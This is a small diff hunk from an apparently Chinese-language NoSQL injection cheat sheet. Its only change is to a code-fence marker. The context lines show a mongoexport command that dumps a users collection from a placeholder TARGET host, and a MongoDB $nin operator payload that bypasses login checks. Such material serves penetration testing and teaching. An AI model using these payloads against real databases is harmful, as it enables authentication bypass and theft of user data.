@@ -200,7 +200,7 @@ mongoexport --host TARGET --port 27017 -d database_name -c users --query='{"role
 
 // $nin 绕过（不在空数组中 = 所有）
 {"username": {"$nin": []}, "password": {"$nin": []}}
-```
+```markdown
 
 #### URL 参数格式
 
